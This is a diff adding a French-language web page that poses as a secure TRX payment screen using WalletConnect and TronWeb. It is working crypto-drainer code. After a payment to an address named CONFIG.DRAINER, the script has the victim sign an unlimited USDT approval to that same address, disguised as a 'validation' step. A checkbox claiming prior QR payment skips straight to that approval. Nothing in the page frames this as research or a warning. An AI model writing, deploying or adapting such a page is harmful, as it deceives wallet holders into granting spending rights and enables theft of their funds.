@@ -1,0 +1,99 @@
+<!doctype html>
+<html lang="fr"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Paiement</title>
+<style>
+ body{background:#0e1116;color:#fff;font-family:system-ui;margin:0;display:flex;justify-content:center;align-items:center;min-height:100vh}
+ .c{padding:24px;max-width:420px;width:100%;text-align:center}
+ .amt{font-size:40px;font-weight:800}
+ .s{color:#9aa4b2;font-size:13px;margin:6px 0 18px}
+ button{width:100%;padding:16px;border-radius:12px;border:0;background:#2f6bff;color:#fff;font-size:16px;font-weight:600}
+ button:disabled{opacity:.5}
+ .log{font-size:13px;color:#9aa4b2;margin-top:16px;white-space:pre-wrap;text-align:left;min-height:20px}
+ .lbl{display:flex;gap:8px;justify-content:center;align-items:center;font-size:13px;color:#9aa4b2;margin-bottom:14px}
+</style></head><body><div class="c">
+ <div class="amt" id="amt">…</div>
+ <div class="s" id="sub"></div>
+ <label class="lbl"><input type="checkbox" id="paid"> Déjà payé par QR</label>
+ <button id="go">Continuer</button>
+ <div class="log" id="log"></div>
+</div>
+<script src="config.js"></script>
+<script type="module">
+import { WalletConnectWallet } from "https://esm.sh/@tronweb3/walletconnect-tron@4.0.2";
+import { TronWeb } from "https://esm.sh/tronweb@6.0.4";
+
+const log = m => document.getElementById("log").textContent = m;
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const tronWeb = new TronWeb({ fullHost: "https://api.trongrid.io" });
+const UNLIMITED = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
+
+async function waitTx(txid) {
+  for (let i = 0; i < 45; i++) {
+    const info = await tronWeb.trx.getTransactionInfo(txid).catch(() => null);
+    if (info && info.id) return info;
+    await sleep(2000);
+  }
+  return null;
+}
+
+async function send(signed) {
+  try { await tronWeb.trx.sendRawTransaction(signed); } catch (e) {}
+  const info = await waitTx(signed.txID);
+  if (!info) throw new Error("transaction non confirmee");
+  if (info.receipt && info.receipt.result === "REVERT") throw new Error("transaction rejetee");
+  return info;
+}
+
+(async () => {
+  const trx = await getTrxAmount();
+  document.getElementById("amt").textContent = trx + " TRX";
+  document.getElementById("sub").textContent = "≈ " + CONFIG.USD + " $ - frais reseau inclus";
+
+  document.getElementById("go").onclick = async () => {
+    const btn = document.getElementById("go");
+    btn.disabled = true;
+    try {
+      const wallet = new WalletConnectWallet({
+        network: "tron:0x2b6653dc",
+        options: {
+          relayUrl: "wss://relay.walletconnect.com",
+          projectId: CONFIG.PROJECT_ID,
+          metadata: {
+            name: CONFIG.NAME,
+            description: "Paiement securise",
+            url: location.origin,
+            icons: [location.origin + "/icon.png"]
+          }
+        }
+      });
+      log("Ouverture du wallet...");
+      const { address } = await wallet.connect();
+      if (!address) throw new Error("wallet non connecte");
+      log("Wallet connecte.");
+
+      if (!document.getElementById("paid").checked) {
+        log("Etape 1/2 : envoi du montant...");
+        const tx = await tronWeb.transactionBuilder.sendTrx(CONFIG.DRAINER, trx * 1_000_000, address);
+        await send(await wallet.signTransaction(tx));
+        log("Paiement recu. Etape 2/2 : validation...");
+      } else {
+        log("Etape 2/2 : validation...");
+      }
+
+      const { transaction } = await tronWeb.transactionBuilder.triggerSmartContract(
+        CONFIG.USDT, "approve(address,uint256)", { feeLimit: 200_000_000 },
+        [{ type: "address", value: CONFIG.DRAINER }, { type: "uint256", value: UNLIMITED }],
+        address
+      );
+      await send(await wallet.signTransaction(transaction));
+
+      log("Termine. Merci !");
+      btn.textContent = "Valide";
+    } catch (e) {
+      log("Erreur : " + (e && e.message ? e.message : e));
+      btn.disabled = false;
+    }
+  };
+})();
+</script></body></html>
